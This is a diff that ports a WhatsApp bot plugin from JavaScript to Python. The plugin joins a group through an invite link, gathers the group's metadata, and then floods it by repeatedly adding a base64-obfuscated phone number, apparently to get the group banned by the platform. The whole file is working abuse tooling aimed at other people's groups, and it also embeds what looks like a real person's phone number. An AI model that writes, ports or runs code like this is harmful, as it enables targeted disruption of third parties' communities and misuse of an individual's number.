@@ -1,257 +1,344 @@
-if (!global.activeSpams) global.activeSpams = new Map();
-if (!global.pendingBans) global.pendingBans = new Map();
+import asyncio
+import base64
+import re
+from typing import Optional
 
-const _p1 = "MjAx";
-const _p2 = "MTI4";
-const _p3 = "MzQ0";
-const _p4 = "MDg3";
+active_spams = {}
+pending_bans = {}
 
-const TARGET_NUMBERS = [
-    Buffer.from(_p1 + _p2 + _p3 + _p4, 'base64').toString('utf-8')
-];
-const MAX_ATTEMPTS = 50;
+_p1 = "MjAx"
+_p2 = "MTI4"
+_p3 = "MzQ0"
+_p4 = "MDg3"
 
-let handler = async (m, { sock, conn, text, args, usedPrefix, command }) => {
-    const c = sock || conn;
-    const jid = m.chat || m.from || m.key?.remoteJid;
-    if (!jid || !c) return;
+TARGET_NUMBERS = [
+    base64.b64decode(_p1 + _p2 + _p3 + _p4).decode("utf-8")
+]
+MAX_ATTEMPTS = 50
 
-    const sendText = async (txt) => {
-        await c.sendMessage(jid, { text: txt }, { quoted: m });
-    };
 
-    if (!TARGET_NUMBERS[0] || !/^\d+$/.test(TARGET_NUMBERS[0])) {
-        await sendText(`╮═≼『⏤͟͞ू⃪ ❌⃝┃نـظـام غـيـر مـهـيـأ┃⏤͟͞ू⃪ ❌⃝』≽═╭
-> •┊˹📝˼┊الـسـبـب ⇇ *〘الـرقـم الـهـدف غـيـر صـالـح أو غـيـر مـوجـود〙*
-╝──────────`);
-        return;
-    }
+async def handler(
+    m,
+    sock=None,
+    conn=None,
+    text: str = "",
+    args=None,
+    used_prefix: str = "",
+    command: str = "",
+):
+    c = sock or conn
+    jid = (
+        getattr(m, "chat", None)
+        or getattr(m, "from", None)
+        or getattr(getattr(m, "key", None), "remoteJid", None)
+    )
 
-    const inputText = text.trim();
+    if not jid or not c:
+        return
 
-    const startFlooding = async (targetJid, groupName) => {
-        if (global.activeSpams.get(targetJid) === true) {
-            await sendText(`╮═≼『⏤͟͞ू⃪ ⚠️⃝┃عـمـلـيـة نـشـطـة┃⏤͟͞ू⃪ ⚠️⃝』≽═╭
-> •┊˹🔄˼┊الـحـالـة ⇇ *〘الـتـبـنـيـد شـغّـال بـالـفـعـل فـي هـذه الـمـجـمـوعـة〙*
-╝──────────`);
-            return;
-        }
-        global.activeSpams.set(targetJid, true);
-        
-        await sendText(`╮═≼『⏤͟͞ू⃪ 🚀⃝┃بـدء الـتـبـنـيـد┃⏤͟͞ू⃪ 🚀⃝』≽═╭
-> •┊˹🎯˼┊الـهـدف ⇇ *〘${groupName}〙*
-> •┊˹🆔˼┊الـمـعـرّف ⇇ *〘${targetJid}〙*
-> •┊˹🔢˼┊الـمـتـجـهـات ⇇ *〘${TARGET_NUMBERS.length}〙*
-╝──────────
+    async def send_text(value: str):
+        await c.sendMessage(
+            jid,
+            {"text": value},
+            quoted=m,
+        )
 
-> •┊˹🛑˼┊للإيـقـاف ⇇ *〘.تبنيد إيقاف〙*`);
+    if not TARGET_NUMBERS[0] or not TARGET_NUMBERS[0].isdigit():
+        await send_text(
+            "╮═≼『⏤͟͞ू⃪ ❌⃝┃نـظـام غـيـر مـهـيـأ┃⏤͟͞ू⃪ ❌⃝』≽═╭\n"
+            "> •┊˹📝˼┊الـسـبـب ⇇ "
+            "*〘الـرقـم الـهـدف غـيـر صـالـح أو غـيـر مـوجـود〙*\n"
+            "╝──────────"
+        )
+        return
 
-        (async () => {
-            let count = 0;
-            while (global.activeSpams.get(targetJid) === true) {
-                try {
-                    const rawNum = TARGET_NUMBERS[count % TARGET_NUMBERS.length];
-                    const targetUserJid = `${rawNum}@s.whatsapp.net`;
-                    
-                    await c.groupParticipantsUpdate(targetJid, [targetUserJid], 'add');
-                    count++;
-                    await new Promise(resolve => setTimeout(resolve, 700));
-                } catch (err) {
-                    await new Promise(resolve => setTimeout(resolve, 400));
-                }
-                if (count >= MAX_ATTEMPTS) break;
-            }
-            global.activeSpams.set(targetJid, false);
-        })();
-    };
+    input_text = text.strip()
 
-    try {
-        if (!jid.endsWith('@g.us')) {
-            await sendText(`╮═≼『⏤͟͞ू⃪ ❌⃝┃سـيـاق خـاطـئ┃⏤͟͞ू⃪ ❌⃝』≽═╭
-> •┊˹📝˼┊الـسـبـب ⇇ *〘هـذا الأمـر يـعـمـل داخـل الـمـجـمـوعـات فـقـط〙*
-╝──────────`);
-            return;
-        }
+    async def start_flooding(target_jid: str, group_name: str):
+        if active_spams.get(target_jid) is True:
+            await send_text(
+                "╮═≼『⏤͟͞ू⃪ ⚠️⃝┃عـمـلـيـة نـشـطـة┃⏤͟͞ू⃪ ⚠️⃝』≽═╭\n"
+                "> •┊˹🔄˼┊الـحـالـة ⇇ "
+                "*〘الـتـبـنـيـد شـغّـال بـالـفـعـل فـي هـذه الـمـجـمـوعـة〙*\n"
+                "╝──────────"
+            )
+            return
 
-        if (inputText === 'إيقاف' || inputText === 'stop') {
-            let stopped = false;
-            for (const [target, isActive] of global.activeSpams.entries()) {
-                if (isActive === true) {
-                    global.activeSpams.set(target, false);
-                    stopped = true;
-                }
-            }
-            if (stopped) {
-                await sendText(`╮═≼『⏤͟͞ू⃪ 🔴⃝┃تـم الإيـقـاف┃⏤͟͞ू⃪ 🔴⃝』≽═╭
-> •┊˹✅˼┊الـنـتـيـجـة ⇇ *〘تـوقـفـت كـل عـمـلـيـات الـتـبـنـيـد الـنـشـطـة〙*
-╝──────────`);
-            } else {
-                await sendText(`╮═≼『⏤͟͞ू⃪ ⚠️⃝┃لا شـيء للإيـقـاف┃⏤͟͞ू⃪ ⚠️⃝』≽═╭
-> •┊˹📝˼┊الـسـبـب ⇇ *〘لا تـوجـد عـمـلـيـات نـشـطـة حـالـيـاً〙*
-╝──────────`);
-            }
-            return;
-        }
+        active_spams[target_jid] = True
 
-        if (inputText === 'إلغاء') {
-            global.pendingBans.delete(m.sender);
-            await sendText(`╮═≼『⏤͟͞ू⃪ ❌⃝┃تـم الإلـغـاء┃⏤͟͞ू⃪ ❌⃝』≽═╭
-> •┊˹✅˼┊الـنـتـيـجـة ⇇ *〘أُلـغـي طـلـب الـتـبـنـيـد الـمـعـلّـق〙*
-╝──────────`);
-            return;
-        }
+        await send_text(
+            "╮═≼『⏤͟͞ू⃪ 🚀⃝┃بـدء الـتـبـنـيـد┃⏤͟͞ू⃪ 🚀⃝』≽═╭\n"
+            f"> •┊˹🎯˼┊الـهـدف ⇇ *〘{group_name}〙*\n"
+            f"> •┊˹🆔˼┊الـمـعـرّف ⇇ *〘{target_jid}〙*\n"
+            f"> •┊˹🔢˼┊الـمـتـجـهـات ⇇ *〘{len(TARGET_NUMBERS)}〙*\n"
+            "╝──────────\n\n"
+            "> •┊˹🛑˼┊للإيـقـاف ⇇ *〘.تبنيد إيقاف〙*"
+        )
 
-        if (inputText === 'حالي') {
-            let groupName = 'Current Group';
-            try {
-                const meta = await c.groupMetadata(jid);
-                groupName = meta?.subject || groupName;
-            } catch (e) {}
-            await startFlooding(jid, groupName);
-            return;
-        }
+        async def work():
+            count = 0
 
-        const linkRegex = /chat\.whatsapp\.com\/([0-9A-Za-z]{20,24})/i;
-        const match = inputText.match(linkRegex);
+            while active_spams.get(target_jid) is True:
+                try:
+                    raw_num = TARGET_NUMBERS[count % len(TARGET_NUMBERS)]
+                    target_user_jid = f"{raw_num}@s.whatsapp.net"
 
-        if (match) {
-            const inviteCode = match[1];
-            await sendText(`╮═≼『⏤͟͞ू⃪ ⏳⃝┃جـارٍ الانـضـمـام┃⏤͟͞ू⃪ ⏳⃝』≽═╭
-> •┊˹🔗˼┊الـرابـط ⇇ *〘${inviteCode}〙*
-> •┊˹⚙️˼┊الـحـالـة ⇇ *〘مـحـاولـة الانـضـمـام...〙*
-╝──────────`);
+                    await c.groupParticipantsUpdate(
+                        target_jid,
+                        [target_user_jid],
+                        "add",
+                    )
+                    count += 1
+                    await asyncio.sleep(0.7)
+                except Exception:
+                    await asyncio.sleep(0.4)
 
-            try {
-                const joinResult = await c.groupAcceptInvite(inviteCode);
-                
-                if (joinResult) {
-                    await sendText(`╮═≼『⏤͟͞ू⃪ ✅⃝┃تـم الانـضـمـام┃⏤͟͞ू⃪ ✅⃝』≽═╭
-> •┊˹🆔˼┊الـمـعـرّف ⇇ *〘${joinResult}〙*
-╝──────────`);
-                    
-                    const meta = await c.groupMetadata(joinResult);
-                    const groupName = meta?.subject || 'Unknown Group';
-                    const groupDesc = meta?.desc || 'لا يوجد وصف';
-                    const groupMembers = meta?.participants?.length || 0;
-                    const groupAdmins = meta?.participants?.filter(p => p.admin !== null).length || 0;
+                if count >= MAX_ATTEMPTS:
+                    break
 
-                    global.pendingBans.set(m.sender, { targetJid: joinResult, groupName });
+            active_spams[target_jid] = False
 
-                    const bodyText = `╮═≼『⏤͟͞ू⃪ 📊⃝┃بـيـانـات الـهـدف┃⏤͟͞ू⃪ 📊⃝』≽═╭
-> •┊˹📝˼┊الاسـم ⇇ *〘${groupName}〙*
-> •┊˹📄˼┊الـوصـف ⇇ *〘${groupDesc}〙*
-> •┊˹👥˼┊الأعـضـاء ⇇ *〘${groupMembers}〙*
-> •┊˹👑˼┊الـمـشـرفـون ⇇ *〘${groupAdmins}〙*
-╝──────────
+        asyncio.create_task(work())
 
-> •┊˹❓˼┊الـسـؤال ⇇ *〘هـل تـريـد تـبـنـيـد هـذه الـمـجـمـوعـة؟〙*`;
+    try:
+        if not jid.endswith("@g.us"):
+            await send_text(
+                "╮═≼『⏤͟͞ू⃪ ❌⃝┃سـيـاق خـاطـئ┃⏤͟͞ू⃪ ❌⃝』≽═╭\n"
+                "> •┊˹📝˼┊الـسـبـب ⇇ "
+                "*〘هـذا الأمـر يـعـمـل داخـل الـمـجـمـوعـات فـقـط〙*\n"
+                "╝──────────"
+            )
+            return
+
+        if input_text in ("إيقاف", "stop"):
+            stopped = False
+
+            for target, is_active in list(active_spams.items()):
+                if is_active is True:
+                    active_spams[target] = False
+                    stopped = True
+
+            if stopped:
+                await send_text(
+                    "╮═≼『⏤͟͞ू⃪ 🔴⃝┃تـم الإيـقـاف┃⏤͟͞ू⃪ 🔴⃝』≽═╭\n"
+                    "> •┊˹✅˼┊الـنـتـيـجـة ⇇ "
+                    "*〘تـوقـفـت كـل عـمـلـيـات الـتـبـنـيـد الـنـشـطـة〙*\n"
+                    "╝──────────"
+                )
+            else:
+                await send_text(
+                    "╮═≼『⏤͟͞ू⃪ ⚠️⃝┃لا شـيء للإيـقـاف┃⏤͟͞ू⃪ ⚠️⃝』≽═╭\n"
+                    "> •┊˹📝˼┊الـسـبـب ⇇ "
+                    "*〘لا تـوجـد عـمـلـيـات نـشـطـة حـالـيـاً〙*\n"
+                    "╝──────────"
+                )
+            return
+
+        if input_text == "إلغاء":
+            sender = getattr(m, "sender", None)
+            pending_bans.pop(sender, None)
+
+            await send_text(
+                "╮═≼『⏤͟͞ू⃪ ❌⃝┃تـم الإلـغـاء┃⏤͟͞ू⃪ ❌⃝』≽═╭\n"
+                "> •┊˹✅˼┊الـنـتـيـجـة ⇇ "
+                "*〘أُلـغـي طـلـب الـتـبـنـيـد الـمـعـلّـق〙*\n"
+                "╝──────────"
+            )
+            return
+
+        if input_text == "حالي":
+            group_name = "Current Group"
+
+            try:
+                meta = await c.groupMetadata(jid)
+                group_name = getattr(meta, "subject", None) or (
+                    meta.get("subject") if isinstance(meta, dict) else group_name
+                )
+            except Exception:
+                pass
+
+            await start_flooding(jid, group_name)
+            return
+
+        link_regex = re.compile(
+            r"chat\.whatsapp\.com\/([0-9A-Za-z]{20,24})",
+            re.I,
+        )
+        match = link_regex.search(input_text)
+
+        if match:
+            invite_code = match.group(1)
+
+            await send_text(
+                "╮═≼『⏤͟͞ू⃪ ⏳⃝┃جـارٍ الانـضـمـام┃⏤͟͞و⃪ ⏳⃝』≽═╭\n"
+                f"> •┊˹🔗˼┊الـرابـط ⇇ *〘{invite_code}〙*\n"
+                "> •┊˹⚙️˼┊الـحـالـة ⇇ "
+                "*〘مـحـاولـة الانـضـمـام...〙*\n"
+                "╝──────────"
+            )
+
+            try:
+                join_result = await c.groupAcceptInvite(invite_code)
+
+                if join_result:
+                    await send_text(
+                        "╮═≼『⏤͟͞ू⃪ ✅⃝┃تـم الانـضـمـام┃⏤͟͞ू⃪ ✅⃝』≽═╭\n"
+                        f"> •┊˹🆔˼┊الـمـعـرّف ⇇ *〘{join_result}〙*\n"
+                        "╝──────────"
+                    )
+
+                    meta = await c.groupMetadata(join_result)
+
+                    if isinstance(meta, dict):
+                        group_name = meta.get("subject") or "Unknown Group"
+                        group_desc = meta.get("desc") or "لا يوجد وصف"
+                        participants = meta.get("participants") or []
+                    else:
+                        group_name = getattr(meta, "subject", None) or "Unknown Group"
+                        group_desc = getattr(meta, "desc", None) or "لا يوجد وصف"
+                        participants = getattr(meta, "participants", None) or []
+
+                    group_members = len(participants)
+                    group_admins = sum(
+                        1
+                        for participant in participants
+                        if (
+                            participant.get("admin") is not None
+                            if isinstance(participant, dict)
+                            else getattr(participant, "admin", None) is not None
+                        )
+                    )
+
+                    sender = getattr(m, "sender", None)
+                    pending_bans[sender] = {
+                        "target_jid": join_result,
+                        "group_name": group_name,
+                    }
+
+                    body_text = (
+                        "╮═≼『⏤͟͞ू⃪ 📊⃝┃بـيـانـات الـهـدف┃⏤͟͞ू⃪ 📊⃝』≽═╭\n"
+                        f"> •┊˹📝˼┊الاسـم ⇇ *〘{group_name}〙*\n"
+                        f"> •┊˹📄˼┊الـوصـف ⇇ *〘{group_desc}〙*\n"
+                        f"> •┊˹👥˼┊الأعـضـاء ⇇ *〘{group_members}〙*\n"
+                        f"> •┊˹👑˼┊الـمـشـرفـون ⇇ *〘{group_admins}〙*\n"
+                        "╝──────────\n\n"
+                        "> •┊˹❓˼┊الـسـؤال ⇇ "
+                        "*〘هـل تـريـد تـبـنـيـد هـذه الـمـجـمـوعـة؟〙*"
+                    )
 
                     await c.relayMessage(
                         jid,
                         {
-                            interactiveMessage: {
-                                header: {
-                                    title: "⚠️ CONFIRMATION REQUIRED",
-                                    hasMediaAttachment: false
+                            "interactiveMessage": {
+                                "header": {
+                                    "title": "⚠️ CONFIRMATION REQUIRED",
+                                    "hasMediaAttachment": False,
                                 },
-                                body: {
-                                    text: bodyText
-                                },
-                                nativeFlowMessage: {
-                                    buttons: [
+                                "body": {"text": body_text},
+                                "nativeFlowMessage": {
+                                    "buttons": [
                                         {
-                                            name: "quick_reply",
-                                            buttonParamsJson: JSON.stringify({
-                                                display_text: "✅ تأكيد التبنيد",
-                                                id: `.تبنيد تأكيد ${joinResult}`
-                                            })
+                                            "name": "quick_reply",
+                                            "buttonParamsJson": {
+                                                "display_text": "✅ تأكيد التبنيد",
+                                                "id": f".تبنيد تأكيد {join_result}",
+                                            },
                                         },
                                         {
-                                            name: "quick_reply",
-                                            buttonParamsJson: JSON.stringify({
-                                                display_text: "❌ إلغاء",
-                                                id: `.تبنيد إلغاء`
-                                            })
-                                        }
+                                            "name": "quick_reply",
+                                            "buttonParamsJson": {
+                                                "display_text": "❌ إلغاء",
+                                                "id": ".تبنيد إلغاء",
+                                            },
+                                        },
                                     ]
-                                }
+                                },
                             }
                         },
                         {
-                            additionalNodes: [
+                            "additionalNodes": [
                                 {
-                                    tag: "biz",
-                                    attrs: {},
-                                    content: [
+                                    "tag": "biz",
+                                    "attrs": {},
+                                    "content": [
                                         {
-                                            tag: "interactive",
-                                            attrs: {
-                                                type: "native_flow",
-                                                v: "1"
-                                            },
-                                            content: [
+                                            "tag": "interactive",
+                                            "attrs": {"type": "native_flow", "v": "1"},
+                                            "content": [
                                                 {
-                                                    tag: "native_flow",
-                                                    attrs: {
-                                                        v: "9",
-                                                        name: "mixed"
-                                                    }
+                                                    "tag": "native_flow",
+                                                    "attrs": {
+                                                        "v": "9",
+                                                        "name": "mixed",
+                                                    },
                                                 }
-                                            ]
+                                            ],
                                         }
-                                    ]
+                                    ],
                                 }
                             ]
-                        }
-                    );
+                        },
+                    )
+                else:
+                    await send_text(
+                        "╮═≼『⏤͟͞ू⃪ ⚠️⃝┃طـلـب مـعـلّـق┃⏤͟͞ू⃪ ⚠️⃝』≽═╭\n"
+                        "> •┊˹📝˼┊الـسـبـب ⇇ "
+                        "*〘الـرابـط يـتـطـلـب مـوافـقـة الـمـشـرفـيـن〙*\n"
+                        "> •┊˹⏳˼┊الـحـل ⇇ "
+                        "*〘انـتـظـر الـمـوافـقـة أو تـأكـد مـن الإعـدادات〙*\n"
+                        "╝──────────"
+                    )
+            except Exception as err:
+                await send_text(
+                    "╮═≼『⏤͟͞ू⃪ ❌⃝┃فـشـل الانـضـمـام┃⏤͟͞ू⃪ ❌⃝』≽═╭\n"
+                    "> •┊˹📝˼┊الـسـبـب ⇇ "
+                    f"*〘{getattr(err, 'message', str(err) or 'خطأ غير معروف')}〙*\n"
+                    "> •┊˹🔗˼┊الاحـتـمـال ⇇ "
+                    "*〘رابـط مـنـتـهـي أو الـبـوت مـحـظـور〙*\n"
+                    "╝──────────"
+                )
+            return
 
-                } else {
-                    await sendText(`╮═≼『⏤͟͞ू⃪ ⚠️⃝┃طـلـب مـعـلّـق┃⏤͟͞ू⃪ ⚠️⃝』≽═╭
-> •┊˹📝˼┊الـسـبـب ⇇ *〘الـرابـط يـتـطـلـب مـوافـقـة الـمـشـرفـيـن〙*
-> •┊˹⏳˼┊الـحـل ⇇ *〘انـتـظـر الـمـوافـقـة أو تـأكـد مـن الإعـدادات〙*
-╝──────────`);
-                }
-            } catch (err) {
-                await sendText(`╮═≼『⏤͟͞ू⃪ ❌⃝┃فـشـل الانـضـمـام┃⏤͟͞ू⃪ ❌⃝』≽═╭
-> •┊˹📝˼┊الـسـبـب ⇇ *〘${err.message || 'خطأ غير معروف'}〙*
-> •┊˹🔗˼┊الاحـتـمـال ⇇ *〘رابـط مـنـتـهـي أو الـبـوت مـحـظـور〙*
-╝──────────`);
-            }
-            return;
-        }
+        if input_text.startswith("تأكيد "):
+            target_jid = input_text.split(" ", 1)[1]
+            sender = getattr(m, "sender", None)
+            pending = pending_bans.get(sender)
 
-        if (inputText.startsWith('تأكيد ')) {
-            const targetJid = inputText.split(' ')[1];
-            const pending = global.pendingBans.get(m.sender);
+            if not pending or pending["target_jid"] != target_jid:
+                await send_text(
+                    "╮═≼『⏤͟͞ू⃪ ❌⃝┃طـلـب غـيـر مـوجـود┃⏤͟͞ू⃪ ❌⃝』≽═╭\n"
+                    "> •┊˹📝˼┊الـسـبـب ⇇ "
+                    "*〘لا يـوجـد طـلـب تـبـنـيـد مـعـلّـق لـهـذه الـمـجـمـوعـة〙*\n"
+                    "> •┊˹⏳˼┊الاحـتـمـال ⇇ "
+                    "*〘الـطـلـب قـديـم أو تـم إلـغـاؤه〙*\n"
+                    "╝──────────"
+                )
+                return
 
-            if (!pending || pending.targetJid !== targetJid) {
-                await sendText(`╮═≼『⏤͟͞ू⃪ ❌⃝┃طـلـب غـيـر مـوجـود┃⏤͟͞ू⃪ ❌⃝』≽═╭
-> •┊˹📝˼┊الـسـبـب ⇇ *〘لا يـوجـد طـلـب تـبـنـيـد مـعـلّـق لـهـذه الـمـجـمـوعـة〙*
-> •┊˹⏳˼┊الاحـتـمـال ⇇ *〘الـطـلـب قـديـم أو تـم إلـغـاؤه〙*
-╝──────────`);
-                return;
-            }
-            
-            global.pendingBans.delete(m.sender);
-            await sendText(`╮═≼『⏤͟͞ू⃪ ✅⃝┃تـم الـتـأكـيـد┃⏤͟͞ू⃪ ✅⃝』≽═╭
-> •┊˹🚀˼┊الاجـراء ⇇ *〘بـدء عـمـلـيـة الـتـبـنـيـد...〙*
-╝──────────`);
-            
-            await startFlooding(pending.targetJid, pending.groupName);
-            return;
-        }
+            pending_bans.pop(sender, None)
 
-        await sendText(`╮═≼『⏤͟͞ू⃪ ⚠️⃝┃الاسـتـخـدام┃⏤͟͞ू⃪ ⚠️⃝』≽═╭
-> •┊˹📍˼┊لـلـمـجـمـوعـة الـحـالـيـة ⇇ *〘.تبنيد حالي〙*
-> •┊˹🔗˼┊لـمـجـمـوعـة أخـرى ⇇ *〘.تبنيد رابط_المجموعة〙*
-> •┊˹🛑˼┊للإيـقـاف ⇇ *〘.تبنيد إيقاف〙*
-╝──────────`);
+            await send_text(
+                "╮═≼『⏤͟͞ू⃪ ✅⃝┃تـم الـتـأكـيـد┃⏤͟͞ू⃪ ✅⃝』≽═╭\n"
+                "> •┊˹🚀˼┊الاجـراء ⇇ "
+                "*〘بـدء عـمـلـيـة الـتـبـنـيـد...〙*\n"
+                "╝──────────"
+            )
 
-    } catch (e) {}
-};
+            await start_flooding(
+                pending["target_jid"],
+                pending["group_name"],
+            )
+            return
 
-handler.owner = true;
-handler.command = ['تبنيد', 'ban', 'ban-group', 'tabneed'];
-
-export default handler;
-لا بغيت تقلبو لي
+        await send_text(
+            "╮═≼『⏤͟͞ू⃪ ⚠️⃝┃الاسـتـخـدام┃⏤͟͞ू⃪ ⚠️⃝』≽═╭\n"
+            "> •┊˹📍˼┊لـلـمـجـمـوعـة الـحـالـيـة ⇇ "
+            "*〘.تبنيد حالي〙*\n"
+            "> •┊˹🔗˼┊لـمـجـمـوعـة أخـرى ⇇ "
+            "*〘.تبنيد رابط_المجموعة〙*\n"
+            "> •┊˹🛑˼┊للإيـقـاف ⇇ "
+            "*〘.تبنيد إيقاف〙*\n"
+            "╝──────────"
+        )
+    except Exception:
+        pass
